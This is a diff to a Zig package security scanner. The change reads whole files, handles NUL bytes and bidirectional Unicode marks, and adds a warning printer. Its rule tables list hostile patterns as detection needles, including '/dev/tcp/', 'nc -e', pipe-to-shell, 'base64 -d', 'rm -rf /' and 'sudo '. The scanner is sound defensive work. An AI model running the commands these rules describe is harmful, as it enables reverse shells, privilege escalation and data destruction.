@@ -29,13 +29,21 @@
 //!   while text-scanning every hook and config (`hooks/*`, `config`, `config.worktree`,
 //!   `modules/*/hooks/*`, `modules/*/config`, `worktrees/*/config`)
 //! - Flags Unicode Trojan Source bidirectional control characters (U+061C, U+202A..U+202E, U+2066..U+2069)
-//! - Chunk-scans text/source/build/script files (up to 64 MiB, flagging >2 MiB and embedded NULs)
-//!   for network exfiltration, credential harvesting, persistence/privilege escalation, obfuscation,
-//!   `DYLD_INSERT_LIBRARIES`, and unsafe subprocess/build execution.
+//! - Reads every file to its end with the same text rules: network exfiltration, credential
+//!   harvesting, persistence/privilege escalation, obfuscation, `DYLD_INSERT_LIBRARIES`, and unsafe
+//!   subprocess/build execution. Nothing guesses whether a file is text or data. Not read are native
+//!   binaries (refused or trusted, see above) and weights with a valid header. Two rules have a
+//!   smaller scope: tokenizer files may hold bidirectional marks, and `.zig` has no eval/exec rule.
+//! - A file with a NUL byte is read twice: each NUL as a space, and without the NULs. In such a file
+//!   the two shortest rules (pipe-to-shell, bidirectional marks) count only with text around them,
+//!   because their few bytes also occur by chance in data.
+//! - A NUL byte alone never refuses a file. A HIGH pattern refuses it, except in a file that holds a
+//!   NUL and has no script mark (script or source ending, `#!`, executable bit, Git hook): there the
+//!   finding is MEDIUM with `warn` set, and the install prints it and goes on.
 //! - Root-only `security.waive:` entries (`path`, `sha256`, `reason`) in `quickpack.yaml` apply
 //!   only during `qpk publish` to content-pinned text-heuristic findings and are ignored in
 //!   dependencies. They never waive symlinks, special files, unexpected native binaries, hidden
-//!   bidirectional Unicode marks, embedded NUL bytes, unsafe or spoofed weights, or unreadable/oversized files.
+//!   bidirectional Unicode marks, unsafe or spoofed weights, or unreadable files.
 
 const std = @import("std");
 const fsopen = @import("fsopen");
@@ -108,6 +116,10 @@ pub const Finding = struct {
     /// Structural, binary, symlink, special-file, bidi, NUL, unsafe/spoofed-weight,
     /// unreadable, oversized, and depth findings always stay `false` and cannot be waived.
     waivable: bool = false,
+    /// Does not refuse the package, but an install prints it (`WarningPrinter`).
+    warn: bool = false,
+    /// A short match without text around it. It is dropped when the file turns out to hold a NUL.
+    bare: bool = false,
 
     pub fn deinit(self: *Finding, a: Allocator) void {
         a.free(self.path);
@@ -173,16 +185,48 @@ pub const ScanReport = struct {
         try self.addFindingWithKind(severity, path, line, rule, detail, false);
     }
 
-    fn addTextFinding(
-        self: *ScanReport,
-        severity: Severity,
-        path: []const u8,
-        line: usize,
-        rule: []const u8,
-        detail: []const u8,
-    ) !void {
-        std.debug.assert(line > 0);
-        try self.addFindingWithKind(severity, path, line, rule, detail, true);
+    /// A MEDIUM finding that an install prints.
+    fn addWarning(self: *ScanReport, path: []const u8, rule: []const u8, detail: []const u8) !void {
+        try self.addFinding(.medium, path, 0, rule, detail);
+        self.findings.items[self.findings.items.len - 1].warn = true;
+    }
+};
+
+/// Prints the `warn` findings of the scans of one package, each of them once: a package is scanned
+/// again after a patch, an adapter and a build.
+pub const WarningPrinter = struct {
+    allocator: Allocator,
+    shown: std.StringHashMapUnmanaged(void) = .empty,
+
+    pub fn deinit(self: *WarningPrinter) void {
+        var it = self.shown.keyIterator();
+        while (it.next()) |k| self.allocator.free(k.*);
+        self.shown.deinit(self.allocator);
+    }
+
+    /// Returns the number of findings printed.
+    pub fn print(self: *WarningPrinter, report: *const ScanReport, package: []const u8) Allocator.Error!usize {
+        var printed: usize = 0;
+        for (report.findings.items) |f| {
+            if (!f.warn) continue;
+            const key = try std.fmt.allocPrint(self.allocator, "{s}:{d}:{s}", .{ f.path, f.line, f.rule });
+            errdefer self.allocator.free(key);
+            const slot = try self.shown.getOrPut(self.allocator, key);
+            if (slot.found_existing) {
+                self.allocator.free(key);
+                continue;
+            }
+            printed += 1;
+            if (f.line > 0) {
+                std.debug.print("qpk: [WARN] {s}:{d} ({s}): {s}\n", .{ f.path, f.line, f.rule, f.detail });
+            } else {
+                std.debug.print("qpk: [WARN] {s} ({s}): {s}\n", .{ f.path, f.rule, f.detail });
+            }
+        }
+        if (printed > 0) {
+            std.debug.print("qpk: security scan of '{s}': {d} warning(s), not refused\n", .{ package, printed });
+        }
+        return printed;
     }
 };
 
@@ -196,7 +240,7 @@ const PatternRule = struct {
 };
 
 const TEXT_RULES = [_]PatternRule{
-    // Network exfiltration / reverse shells (pipe-to-shell handled by `matchesPipeToShell`)
+    // Network exfiltration / reverse shells (pipe-to-shell handled by `pipeToShellEnd`)
     .{ .needle = "/dev/tcp/", .severity = .high, .rule = "reverse-shell" },
     .{ .needle = "nc -e", .severity = .high, .rule = "reverse-shell", .require_word_start = true },
     .{ .needle = "curl ", .severity = .medium, .rule = "network-tool", .require_word_start = true },
@@ -217,7 +261,7 @@ const TEXT_RULES = [_]PatternRule{
     .{ .needle = "crontab ", .severity = .high, .rule = "persistence", .require_word_start = true },
     .{ .needle = "sudo ", .severity = .high, .rule = "priv-escalation", .require_word_start = true },
     .{ .needle = "rm -rf /", .severity = .high, .rule = "destructive-rm" },
-    // Obfuscation / unsafe dynamic execution (`trust_remote_code = true` handled by `matchesTrustRemoteCode`)
+    // Obfuscation / unsafe dynamic execution (`trust_remote_code = true` handled by `trustRemoteCodeAt`)
     .{ .needle = "base64 -d", .severity = .high, .rule = "obfuscated-payload" },
     .{ .needle = "base64 --decode", .severity = .high, .rule = "obfuscated-payload" },
     .{ .needle = "pickle.loads", .severity = .high, .rule = "unsafe-pickle" },
@@ -285,10 +329,14 @@ const KNOWN_TEXT_EXTS = [_][]const u8{
 };
 
 const MAX_TEXT_SCAN_BYTES: u64 = 2 * 1024 * 1024; // 2 MiB threshold before emitting oversized-text-file
-const MAX_CHUNK_SCAN_BYTES: u64 = 64 * 1024 * 1024; // 64 MiB chunked scan cap
 const MAX_SAFETENSORS_HDR_BYTES: u64 = 128 * 1024 * 1024; // 128 MiB max valid safetensors JSON header
-const CHUNK_SIZE: usize = 256 * 1024; // 256 KiB fixed chunk buffer (no fstat-size allocation OOB)
-const CHUNK_OVERLAP_BYTES: usize = 256;
+const MIN_CHUNK_SIZE: usize = 4 * 1024;
+const CHUNK_SIZE: usize = 256 * 1024;
+/// Where a line is longer than the buffer, the next block repeats its last `CUT_OVERLAP` bytes.
+/// Matches that start in the last `CUT_MARGIN` bytes of a block are left to the next one, so every
+/// match is judged once, with `CUT_MARGIN` bytes on both sides.
+const CUT_OVERLAP: usize = 1024;
+const CUT_MARGIN: usize = CUT_OVERLAP / 2;
 const MAX_SCAN_DEPTH: usize = 64;
 
 fn isUnsafeWeightExt(path: []const u8) bool {
@@ -469,15 +517,114 @@ pub fn isValidSafetensorsHeader(header: []const u8, file_size: u64) bool {
 /// - U+202A..U+202E (LRE/RLE/PDF/LRO/RLO) = E2 80 AA..AE
 /// - U+2066..U+2069 (LRI/RLI/FSI/PDI) = E2 81 A6..A9
 pub fn hasBidiTrojanControl(bytes: []const u8) bool {
-    var i: usize = 0;
-    while (i < bytes.len) : (i += 1) {
-        if (bytes[i] == 0xD8 and i + 1 < bytes.len and bytes[i + 1] == 0x9C) return true;
-        if (bytes[i] == 0xE2 and i + 2 < bytes.len) {
-            if (bytes[i + 1] == 0x80 and bytes[i + 2] >= 0xAA and bytes[i + 2] <= 0xAE) return true;
-            if (bytes[i + 1] == 0x81 and bytes[i + 2] >= 0xA6 and bytes[i + 2] <= 0xA9) return true;
+    return nextBidi(bytes, 0) != null;
+}
+
+const VEC = 64;
+const Vec = @Vector(VEC, u8);
+
+fn anyByte(v: Vec, byte: u8) bool {
+    return @reduce(.Or, v == @as(Vec, @splat(byte)));
+}
+
+/// First bidirectional control character that starts at or after `start`.
+fn nextBidi(bytes: []const u8, start: usize) ?usize {
+    var i = start;
+    while (i < bytes.len) {
+        if (i + VEC <= bytes.len) {
+            const v: Vec = bytes[i..][0..VEC].*;
+            if (!anyByte(v, 0xD8) and !anyByte(v, 0xE2)) {
+                i += VEC;
+                continue;
+            }
+        }
+        const end = @min(i + VEC, bytes.len);
+        while (i < end) : (i += 1) {
+            if (bidiLen(bytes[i..]) > 0) return i;
         }
     }
-    return false;
+    return null;
+}
+
+fn bidiLen(b: []const u8) usize {
+    if (b.len >= 2 and b[0] == 0xD8 and b[1] == 0x9C) return 2;
+    if (b.len >= 3 and b[0] == 0xE2) {
+        if (b[1] == 0x80 and b[2] >= 0xAA and b[2] <= 0xAE) return 3;
+        if (b[1] == 0x81 and b[2] >= 0xA6 and b[2] <= 0xA9) return 3;
+    }
+    return 0;
+}
+
+/// Length of the character at the start of `b` when it is text: valid UTF-8, and no control
+/// character but tab and line break. Otherwise 0.
+fn textCharLen(b: []const u8) usize {
+    const n: usize = switch (b[0]) {
+        '\t', '\r', '\n', 0x20...0x7e => return 1,
+        0xC2...0xDF => 2,
+        0xE0...0xEF => 3,
+        0xF0...0xF4 => 4,
+        else => return 0,
+    };
+    return if (n <= b.len and std.unicode.utf8ValidateSlice(b[0..n])) n else 0;
+}
+
+/// Length of the text character that ends right before `end`, or 0.
+fn textCharLenBefore(b: []const u8, end: usize) usize {
+    for (1..@min(end, 4) + 1) |n| {
+        if (textCharLen(b[end - n .. end]) == n) return n;
+    }
+    return 0;
+}
+
+fn isBlank(c: u8) bool {
+    return c == ' ' or c == '\t' or c == '\r' or c == '\n';
+}
+
+const NEAR_BYTES = 64;
+
+/// A space or line break at most `NEAR_BYTES` before `at`, with only text in between.
+fn blankBefore(b: []const u8, at: usize) bool {
+    var k = at;
+    while (k > 0 and at - k < NEAR_BYTES) {
+        if (isBlank(b[k - 1])) return true;
+        const n = textCharLenBefore(b, k);
+        if (n == 0) return false;
+        k -= n;
+    }
+    return k == 0;
+}
+
+fn blankAfter(b: []const u8, at: usize) bool {
+    var k = at;
+    while (k < b.len and k - at < NEAR_BYTES) {
+        if (isBlank(b[k])) return true;
+        const n = textCharLen(b[k..]);
+        if (n == 0) return false;
+        k += n;
+    }
+    return k == b.len;
+}
+
+/// In a file with a NUL, a bidirectional mark counts only inside `MIN_BIDI_TEXT` bytes of text that
+/// hold a space or line break near it. In 229 MB of real binary files a rule without this matched
+/// 8895 times, and with it never.
+const MIN_BIDI_TEXT = 24;
+
+fn bidiInText(b: []const u8, at: usize) bool {
+    const after = at + bidiLen(b[at..]);
+    var lo = at;
+    while (lo > 0 and at - lo < MIN_BIDI_TEXT) {
+        const n = textCharLenBefore(b, lo);
+        if (n == 0) break;
+        lo -= n;
+    }
+    var hi = after;
+    while (hi < b.len and hi - after < MIN_BIDI_TEXT) {
+        const n = textCharLen(b[hi..]);
+        if (n == 0) break;
+        hi += n;
+    }
+    return hi - lo >= MIN_BIDI_TEXT and (blankBefore(b, at) or blankAfter(b, after));
 }
 
 fn isIdentChar(c: u8) bool {
@@ -507,57 +654,60 @@ fn indexOfPosIgnoreCase(haystack: []const u8, start_index: usize, needle: []cons
 
 /// Detect shell-pipe execution such as `| sh`, `|sh`, `| /bin/sh`, `| bash`, `| zsh`,
 /// `| /usr/bin/env bash` while ignoring logical OR `||` and identifier prefixes like `| shift`.
-fn matchesPipeToShell(line: []const u8) bool {
-    var i: usize = 0;
-    while (i < line.len) : (i += 1) {
-        if (line[i] != '|') continue;
-        if (i > 0 and line[i - 1] == '|') continue;
-        if (i + 1 < line.len and line[i + 1] == '|') continue;
+/// Takes the position of the bar and returns the end of the shell name.
+fn pipeToShellEnd(line: []const u8, bar: usize) ?usize {
+    if (bar > 0 and line[bar - 1] == '|') return null;
+    if (bar + 1 < line.len and line[bar + 1] == '|') return null;
 
-        var j = i + 1;
-        while (j < line.len and (line[j] == ' ' or line[j] == '\t')) : (j += 1) {}
-        if (j >= line.len) continue;
+    var j = bar + 1;
+    while (j < line.len and (line[j] == ' ' or line[j] == '\t')) : (j += 1) {}
+    if (j >= line.len) return null;
 
-        var rem = line[j..];
-        if (startsWithIgnoreCase(rem, "/usr/local/bin/")) {
-            rem = rem["/usr/local/bin/".len..];
-        } else if (startsWithIgnoreCase(rem, "/usr/bin/")) {
-            rem = rem["/usr/bin/".len..];
-        } else if (startsWithIgnoreCase(rem, "/bin/")) {
-            rem = rem["/bin/".len..];
-        }
-
-        if (startsWithIgnoreCase(rem, "env") and rem.len > 3 and (rem[3] == ' ' or rem[3] == '\t')) {
-            var k: usize = 3;
-            while (k < rem.len and (rem[k] == ' ' or rem[k] == '\t')) : (k += 1) {}
-            rem = rem[k..];
-        }
-
-        const shells = [_][]const u8{ "bash", "zsh", "sh" };
-        for (shells) |sh| {
-            if (startsWithIgnoreCase(rem, sh)) {
-                if (rem.len == sh.len) return true;
-                const next = rem[sh.len];
-                if (isIdentChar(next) or next == ',' or next == '.' or next == ':' or next == '[' or next == '(' or next == '=') continue;
-                // Ignore Zig payload captures like `for (shapes) |sh| {` where `|sh|` has no piped command.
-                if (next == '|') {
-                    const after_bar = rem[sh.len + 1 ..];
-                    if (after_bar.len == 0 or after_bar[0] == ' ' or after_bar[0] == '\t' or after_bar[0] == '{' or after_bar[0] == '\r') {
-                        continue;
-                    }
-                }
-                return true;
-            }
+    var rem = line[j..];
+    for ([_][]const u8{ "/usr/local/bin/", "/usr/bin/", "/bin/" }) |dir| {
+        if (startsWithIgnoreCase(rem, dir)) {
+            rem = rem[dir.len..];
+            break;
         }
     }
-    return false;
+
+    if (startsWithIgnoreCase(rem, "env") and rem.len > 3 and (rem[3] == ' ' or rem[3] == '\t')) {
+        var k: usize = 3;
+        while (k < rem.len and (rem[k] == ' ' or rem[k] == '\t')) : (k += 1) {}
+        rem = rem[k..];
+    }
+
+    for ([_][]const u8{ "bash", "zsh", "sh" }) |sh| {
+        if (!startsWithIgnoreCase(rem, sh)) continue;
+        const end = line.len - rem.len + sh.len;
+        if (rem.len == sh.len) return end;
+        const next = rem[sh.len];
+        if (isIdentChar(next) or next == ',' or next == '.' or next == ':' or next == '[' or next == '(' or next == '=') continue;
+        // Ignore Zig payload captures like `for (shapes) |sh| {` where `|sh|` has no piped command.
+        if (next == '|') {
+            const after_bar = rem[sh.len + 1 ..];
+            if (after_bar.len == 0 or after_bar[0] == ' ' or after_bar[0] == '\t' or after_bar[0] == '{' or after_bar[0] == '\r') {
+                continue;
+            }
+        }
+        return end;
+    }
+    return null;
+}
+
+/// In a file with a NUL, a pipe to a shell counts only as part of a command: a space or line break
+/// near before the bar, only text in between, and the end of a command after the shell name.
+fn pipeInText(raw_line: []const u8, bar: usize, end: usize) bool {
+    if (end < raw_line.len and std.mem.indexOfScalar(u8, " \t\r;&|)<>\"'`}\\$\x00", raw_line[end]) == null) return false;
+    return blankBefore(raw_line, bar);
 }
 
 /// Detect `trust_remote_code=True` (with optional spaces around `=`, case-insensitive).
-fn matchesTrustRemoteCode(line: []const u8) bool {
-    const key = "trust_remote_code";
-    var pos: usize = 0;
+fn trustRemoteCodeAt(line: []const u8, from: usize, to: usize) ?usize {
+    const key = TRUST_REMOTE_CODE;
+    var pos: usize = from;
     while (indexOfPosIgnoreCase(line, pos, key)) |idx| {
+        if (idx >= to) return null;
         var j = idx + key.len;
         while (j < line.len and (line[j] == ' ' or line[j] == '\t')) : (j += 1) {}
         if (j < line.len and line[j] == '=') {
@@ -565,28 +715,105 @@ fn matchesTrustRemoteCode(line: []const u8) bool {
             while (j < line.len and (line[j] == ' ' or line[j] == '\t')) : (j += 1) {}
             if (startsWithIgnoreCase(line[j..], "true")) {
                 const after = j + 4;
-                if (after >= line.len or !isIdentChar(line[after])) return true;
+                if (after >= line.len or !isIdentChar(line[after])) return idx;
             }
         }
         pos = idx + 1;
     }
-    return false;
+    return null;
 }
 
 fn ruleMatchesLine(line: []const u8, rule: PatternRule) bool {
-    var pos: usize = 0;
+    return ruleMatchAt(line, rule, 0, line.len) != null;
+}
+
+/// First match of `rule` that starts in `[from, to)`.
+fn ruleMatchAt(line: []const u8, rule: PatternRule, from: usize, to: usize) ?usize {
+    var pos: usize = from;
     while (if (rule.ignore_case)
         indexOfPosIgnoreCase(line, pos, rule.needle)
     else
         std.mem.indexOfPos(u8, line, pos, rule.needle)) |idx|
     {
+        if (idx >= to) return null;
         const end = idx + rule.needle.len;
         const ok_start = !rule.require_word_start or (idx == 0 or !isIdentChar(line[idx - 1]));
         const ok_end = !rule.require_word_end or (end >= line.len or !isIdentChar(line[end]));
-        if (ok_start and ok_end) return true;
+        if (ok_start and ok_end) return idx;
         pos = idx + 1;
     }
-    return false;
+    return null;
+}
+
+const TRUST_REMOTE_CODE = "trust_remote_code";
+
+/// Search for the lines that can match a rule of `scanLine`, many times faster than the rules
+/// themselves. It may name a line that no rule matches, but never leaves out one that does: every
+/// needle has at least 5 bytes, so one of its first four byte pairs starts at a multiple of 4.
+const SUSPECT_STRIDE = 4;
+const SuspectNeedle = struct { needle: []const u8 = "", offset: usize = 0 };
+const SuspectTable = struct {
+    /// Row in `needles` for a byte pair, folded with `| 0x20`; 0 for a pair that starts no needle.
+    row: [1 << 16]u8,
+    needles: [160][6]SuspectNeedle,
+};
+
+fn foldedPair(a: u8, b: u8) u16 {
+    return @as(u16, a | 0x20) | (@as(u16, b | 0x20) << 8);
+}
+
+const SUSPECTS: SuspectTable = blk: {
+    @setEvalBranchQuota(20_000);
+    var t: SuspectTable = .{ .row = @splat(0), .needles = @splat(@splat(.{})) };
+    var used: u8 = 0;
+    for (TEXT_RULES ++ DYNAMIC_CODE_RULES ++ [_]PatternRule{.{ .needle = TRUST_REMOTE_CODE, .severity = .high, .rule = "" }}) |rule| {
+        if (rule.needle.len <= SUSPECT_STRIDE) @compileError("needle too short for the search: " ++ rule.needle);
+        for (0..SUSPECT_STRIDE) |offset| {
+            const pair = foldedPair(rule.needle[offset], rule.needle[offset + 1]);
+            if (t.row[pair] == 0) {
+                used += 1;
+                t.row[pair] = used;
+            }
+            const row = &t.needles[t.row[pair]];
+            var k: usize = 0;
+            while (row[k].needle.len > 0) k += 1;
+            row[k] = .{ .needle = rule.needle, .offset = offset };
+        }
+    }
+    break :blk t;
+};
+
+/// First place at or after `start` where a rule of `scanLine` can match, or an earlier place in the
+/// same line.
+fn nextSuspect(b: []const u8, start: usize) ?usize {
+    var i = start - start % SUSPECT_STRIDE;
+    while (i + VEC < b.len) : (i += VEC) {
+        const v: Vec = b[i..][0..VEC].*;
+        const folded: [VEC]u8 = v | @as(Vec, @splat(0x20));
+        var hit: u8 = 0;
+        comptime var k = 0;
+        inline while (k < VEC) : (k += SUSPECT_STRIDE) hit |= SUSPECTS.row[std.mem.readInt(u16, folded[k..][0..2], .little)];
+        if (hit == 0 and !anyByte(v, '|')) continue;
+        if (firstSuspectIn(b, i, i + VEC, start)) |p| return p;
+    }
+    return firstSuspectIn(b, i, b.len, start);
+}
+
+fn firstSuspectIn(b: []const u8, lo: usize, hi: usize, start: usize) ?usize {
+    var first: ?usize = null;
+    for (lo..hi) |i| {
+        if (b[i] == '|' and i >= start and pipeToShellEnd(b, i) != null) first = @min(first orelse i, i);
+        if (i % SUSPECT_STRIDE != 0 or i + 1 == b.len) continue;
+        const row = SUSPECTS.row[foldedPair(b[i], b[i + 1])];
+        if (row == 0) continue;
+        for (&SUSPECTS.needles[row]) |*s| {
+            if (s.needle.len == 0) break;
+            if (i < start + s.offset) continue;
+            const at = i - s.offset;
+            if (startsWithIgnoreCase(b[at..], s.needle)) first = @min(first orelse at, at);
+        }
+    }
+    return first;
 }
 
 /// Detect suspicious `Command::new(...)` shell/network invocations inside Cargo `build.rs`.
@@ -660,10 +887,16 @@ fn matchesCmakeHostileCommand(line: []const u8) bool {
     return false;
 }
 
-fn scanBuildScriptLine(report: *ScanReport, path: []const u8, line_no: usize, line: []const u8, capped: []const u8) !void {
+fn isBuildScript(path: []const u8) bool {
+    return isCargoBuildScript(path) or isCMakeFile(path) or isMakefile(path);
+}
+
+fn scanBuildScriptLine(scan: *FileScan, l: Line) !void {
+    const path = scan.path;
+    const line = l.text;
     if (isCargoBuildScript(path)) {
         if (matchesCargoHostileCommand(line)) {
-            try report.addTextFinding(.high, path, line_no, "cargo-build-shell", capped);
+            try scan.hit(.high, "cargo-build-shell", l, 0, .sure);
         }
         const cargo_high_rules = [_]PatternRule{
             .{ .needle = "std::net::", .severity = .high, .rule = "cargo-build-network" },
@@ -675,23 +908,21 @@ fn scanBuildScriptLine(report: *ScanReport, path: []const u8, line_no: usize, li
             .{ .needle = "env::vars_os(", .severity = .high, .rule = "cargo-build-env-exfil" },
         };
         for (cargo_high_rules) |rule| {
-            if (ruleMatchesLine(line, rule)) {
-                try report.addTextFinding(rule.severity, path, line_no, rule.rule, capped);
-            }
+            if (ruleMatchesLine(line, rule)) try scan.hit(rule.severity, rule.rule, l, 0, .sure);
         }
         if (ruleMatchesLine(line, .{ .needle = "Command::new(", .severity = .medium, .rule = "cargo-build-exec" }) or
             ruleMatchesLine(line, .{ .needle = "std::process::Command", .severity = .medium, .rule = "cargo-build-exec" }))
         {
-            try report.addTextFinding(.medium, path, line_no, "cargo-build-exec", capped);
+            try scan.hit(.medium, "cargo-build-exec", l, 0, .sure);
         }
     } else if (isCMakeFile(path)) {
         if (matchesCmakeFileDownload(line)) {
-            try report.addTextFinding(.high, path, line_no, "cmake-download", capped);
+            try scan.hit(.high, "cmake-download", l, 0, .sure);
         }
         if (matchesCmakeHostileCommand(line)) {
-            try report.addTextFinding(.high, path, line_no, "cmake-hostile-command", capped);
+            try scan.hit(.high, "cmake-hostile-command", l, 0, .sure);
         } else if (indexOfPosIgnoreCase(line, 0, "execute_process") != null) {
-            try report.addTextFinding(.medium, path, line_no, "cmake-execute-process", capped);
+            try scan.hit(.medium, "cmake-execute-process", l, 0, .sure);
         }
     } else if (isMakefile(path)) {
         const mk_rules = [_]PatternRule{
@@ -704,36 +935,289 @@ fn scanBuildScriptLine(report: *ScanReport, path: []const u8, line_no: usize, li
             .{ .needle = "zsh -c", .severity = .high, .rule = "makefile-shell-exec", .require_word_start = true },
         };
         for (mk_rules) |rule| {
-            if (ruleMatchesLine(line, rule)) {
-                try report.addTextFinding(rule.severity, path, line_no, rule.rule, capped);
-            }
+            if (ruleMatchesLine(line, rule)) try scan.hit(rule.severity, rule.rule, l, 0, .sure);
         }
     }
 }
 
-fn scanLine(report: *ScanReport, path: []const u8, line_no: usize, line: []const u8) !void {
-    const snippet = std.mem.trim(u8, line, " \t\r");
-    const capped = snippet[0..@min(snippet.len, 120)];
+/// A line, or the part of a very long line that one block holds.
+const Line = struct {
+    no: usize,
+    /// The bytes that the rules read.
+    text: []const u8,
+    /// The same bytes before a NUL became a space.
+    raw: []const u8,
+    /// Matches that start outside `[from, to)` belong to another block.
+    from: usize,
+    to: usize,
+};
 
-    if (matchesPipeToShell(line)) {
-        try report.addTextFinding(.high, path, line_no, "pipe-to-shell", capped);
+/// How sure a match of the two shortest rules is: `bare` counts only in a file without a NUL.
+const Match = enum { none, bare, sure };
+
+fn scanLine(scan: *FileScan, l: Line) !void {
+    var pipe: Match = .none;
+    var pipe_at: usize = 0;
+    var pos = l.from;
+    while (pipe != .sure) : (pos += 1) {
+        const bar = std.mem.indexOfScalarPos(u8, l.text, pos, '|') orelse break;
+        if (bar >= l.to) break;
+        pos = bar;
+        const end = pipeToShellEnd(l.text, bar) orelse continue;
+        const match: Match = if (pipeInText(l.raw, bar, end)) .sure else .bare;
+        if (pipe == .none or match == .sure) pipe_at = bar;
+        pipe = match;
     }
-    if (matchesTrustRemoteCode(line)) {
-        try report.addTextFinding(.high, path, line_no, "remote-code-exec", capped);
-    }
+    if (pipe != .none) try scan.hit(.high, "pipe-to-shell", l, pipe_at, pipe);
+    if (trustRemoteCodeAt(l.text, l.from, l.to)) |at| try scan.hit(.high, "remote-code-exec", l, at, .sure);
     for (TEXT_RULES) |rule| {
-        if (ruleMatchesLine(line, rule)) {
-            try report.addTextFinding(rule.severity, path, line_no, rule.rule, capped);
+        if (ruleMatchAt(l.text, rule, l.from, l.to)) |at| try scan.hit(rule.severity, rule.rule, l, at, .sure);
+    }
+    if (!isZigSource(scan.path)) {
+        for (DYNAMIC_CODE_RULES) |rule| {
+            if (ruleMatchAt(l.text, rule, l.from, l.to)) |at| try scan.hit(rule.severity, rule.rule, l, at, .sure);
         }
     }
-    if (!isZigSource(path)) {
-        for (DYNAMIC_CODE_RULES) |rule| {
-            if (ruleMatchesLine(line, rule)) {
-                try report.addTextFinding(rule.severity, path, line_no, rule.rule, capped);
+    try scanBuildScriptLine(scan, l);
+}
+
+/// One reading of a file, block by block.
+const TextView = struct {
+    /// Bytes as read.
+    raw: []u8,
+    /// The same bytes with a space for each NUL. The view without NULs uses `raw` for both.
+    text: []u8,
+    len: usize = 0,
+    /// Matches before this position were judged with the block before.
+    from: usize = 0,
+    /// Number of the line at the start of the block.
+    line_no: usize = 1,
+};
+
+/// Applies the text rules to the bytes of one file, given in pieces.
+const FileScan = struct {
+    allocator: Allocator,
+    report: *ScanReport,
+    path: []const u8,
+    /// Findings of this file start here.
+    first_finding: usize,
+    /// The file has a script mark: a NUL in it does not weaken a finding.
+    marked: bool = true,
+    has_nul: bool = false,
+    bidi: Match = .none,
+    total: u64 = 0,
+    spaced: TextView,
+    /// The view without NULs, from the first NUL on.
+    joined: ?TextView = null,
+    /// Checks every line with every rule. Build scripts need it, because their extra rules are not in
+    /// the search for suspect lines.
+    every_line: bool,
+
+    fn init(allocator: Allocator, report: *ScanReport, path: []const u8, expected_size: u64) Allocator.Error!FileScan {
+        const cap: usize = @intCast(std.math.clamp(expected_size +| 1, MIN_CHUNK_SIZE, CHUNK_SIZE));
+        const raw = try allocator.alloc(u8, cap);
+        errdefer allocator.free(raw);
+        const text = try allocator.alloc(u8, cap);
+        return .{
+            .allocator = allocator,
+            .report = report,
+            .path = path,
+            .first_finding = report.findings.items.len,
+            .spaced = .{ .raw = raw, .text = text },
+            .every_line = isBuildScript(path),
+        };
+    }
+
+    fn deinit(self: *FileScan) void {
+        self.allocator.free(self.spaced.raw);
+        self.allocator.free(self.spaced.text);
+        if (self.joined) |v| self.allocator.free(v.raw);
+    }
+
+    /// Free space for the next bytes of the file. Never empty.
+    fn room(self: *FileScan) ScanError![]u8 {
+        if (self.spaced.len == self.spaced.raw.len) try self.judge(&self.spaced, false);
+        return self.spaced.raw[self.spaced.len..];
+    }
+
+    /// Takes the first `n` bytes of `room()` as read.
+    fn take(self: *FileScan, n: usize) ScanError!void {
+        const v = &self.spaced;
+        const new = v.raw[v.len..][0..n];
+        if (!self.has_nul and std.mem.indexOfScalar(u8, new, 0) != null) try self.firstNul();
+        for (v.text[v.len..][0..n], new) |*t, c| t.* = if (c == 0) ' ' else c;
+        if (self.joined) |*j| {
+            for (new) |c| {
+                if (c == 0) continue;
+                if (j.len == j.raw.len) try self.judge(j, false);
+                j.raw[j.len] = c;
+                j.len += 1;
             }
         }
+        v.len += n;
+        self.total += n;
     }
-    try scanBuildScriptLine(report, path, line_no, line, capped);
+
+    fn takeAll(self: *FileScan, bytes: []const u8) ScanError!void {
+        var rest = bytes;
+        while (rest.len > 0) {
+            const dst = try self.room();
+            const n = @min(dst.len, rest.len);
+            @memcpy(dst[0..n], rest[0..n]);
+            try self.take(n);
+            rest = rest[n..];
+        }
+    }
+
+    fn finish(self: *FileScan) ScanError!void {
+        try self.judge(&self.spaced, true);
+        if (self.joined) |*j| try self.judge(j, true);
+        if (self.bidi == .sure or (self.bidi == .bare and !self.has_nul)) {
+            const detail = "contains hidden bidirectional Unicode control characters";
+            if (self.has_nul and !self.marked) {
+                try self.report.addWarning(self.path, "trojan-bidi-unicode", detail);
+            } else {
+                try self.report.addFinding(.high, self.path, 0, "trojan-bidi-unicode", detail);
+            }
+        }
+        if (self.has_nul and self.marked) {
+            try self.report.addWarning(self.path, "embedded-nul-in-text", "text/script file contains NUL bytes");
+        }
+        if (self.total > MAX_TEXT_SCAN_BYTES and (self.marked or !self.has_nul)) {
+            try self.report.addFinding(.medium, self.path, 0, "oversized-text-file", "text/script file exceeds 2 MiB");
+        }
+    }
+
+    /// From here on the file is read a second time, without its NULs. Findings made before follow the
+    /// rules for a file with a NUL.
+    fn firstNul(self: *FileScan) ScanError!void {
+        const raw = try self.allocator.alloc(u8, self.spaced.raw.len);
+        @memcpy(raw[0..self.spaced.len], self.spaced.raw[0..self.spaced.len]);
+        self.joined = self.spaced;
+        self.joined.?.raw = raw;
+        self.joined.?.text = raw;
+        self.has_nul = true;
+
+        const items = self.report.findings.items;
+        var kept = self.first_finding;
+        for (items[self.first_finding..]) |found| {
+            var f = found;
+            if (f.waivable and (f.bare or self.isKnown(f.rule, f.severity, kept))) {
+                switch (f.severity) {
+                    .high => self.report.high_count -= 1,
+                    .medium => self.report.medium_count -= 1,
+                }
+                f.deinit(self.allocator);
+                continue;
+            }
+            if (f.waivable) {
+                makePrintable(f.detail, true);
+                if (f.severity == .high and !self.marked) {
+                    f.severity = .medium;
+                    f.warn = true;
+                    self.report.high_count -= 1;
+                    self.report.medium_count += 1;
+                }
+            }
+            items[kept] = f;
+            kept += 1;
+        }
+        self.report.findings.shrinkRetainingCapacity(kept);
+    }
+
+    /// A file with a NUL gets one finding per rule: its two views mostly find the same.
+    fn isKnown(self: *const FileScan, rule: []const u8, severity: Severity, end: usize) bool {
+        for (self.report.findings.items[self.first_finding..end]) |f| {
+            const found: Severity = if (f.warn) .high else f.severity;
+            if (found == severity and std.mem.eql(u8, f.rule, rule)) return true;
+        }
+        return false;
+    }
+
+    fn hit(self: *FileScan, severity: Severity, rule: []const u8, l: Line, at: usize, match: Match) Allocator.Error!void {
+        const findings = &self.report.findings;
+        if (self.has_nul and (match != .sure or self.isKnown(rule, severity, findings.items.len))) return;
+        // The start of the line, or for a match far into a long line the bytes around it.
+        const line_start = std.mem.trimStart(u8, l.text, " \t\r");
+        const lead = l.text.len - line_start.len;
